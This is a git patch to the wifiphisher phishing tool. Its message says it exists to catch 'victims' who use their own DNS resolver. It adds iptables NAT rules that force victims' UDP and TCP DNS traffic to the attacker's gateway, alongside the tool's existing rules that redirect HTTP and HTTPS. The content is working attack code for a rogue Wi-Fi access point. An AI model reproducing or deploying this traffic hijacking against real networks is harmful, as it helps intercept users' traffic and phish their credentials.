@@ -1,0 +1,30 @@
+From 7970cc10e6a63f245b4ca4a7d5a974cafe35ffe3 Mon Sep 17 00:00:00 2001
+From: Leonidas Vrachnis <leo.al.vra@gmail.com>
+Date: Sat, 18 Jun 2016 20:30:43 +0300
+Subject: [PATCH] Add iptables rules for redicting all DNS requests to local
+ DNS server
+
+usefull in cases where the "victim" is using custom DNS resolver (like 8.8.8.8)
+---
+ wifiphisher/pywifiphisher.py | 8 ++++++++
+ 1 file changed, 8 insertions(+)
+
+diff --git a/wifiphisher/pywifiphisher.py b/wifiphisher/pywifiphisher.py
+index 85e20981..6b87db1c 100644
+--- a/wifiphisher/pywifiphisher.py
++++ b/wifiphisher/pywifiphisher.py
+@@ -873,6 +873,14 @@ def run():
+         ('iptables -t nat -A PREROUTING -p tcp --dport 80 -j DNAT --to-destination %s:%s'
+          % (NETWORK_GW_IP, PORT))
+     )
++    os.system(
++        ('iptables -t nat -A PREROUTING -p udp --dport 53 -j DNAT --to-destination %s:%s'
++         % (NETWORK_GW_IP, 53))
++    )
++    os.system(
++        ('iptables -t nat -A PREROUTING -p tcp --dport 53 -j DNAT --to-destination %s:%s'
++         % (NETWORK_GW_IP, 53))
++    )
+     os.system(
+         ('iptables -t nat -A PREROUTING -p tcp --dport 443 -j DNAT --to-destination %s:%s'
+          % (NETWORK_GW_IP, SSL_PORT))
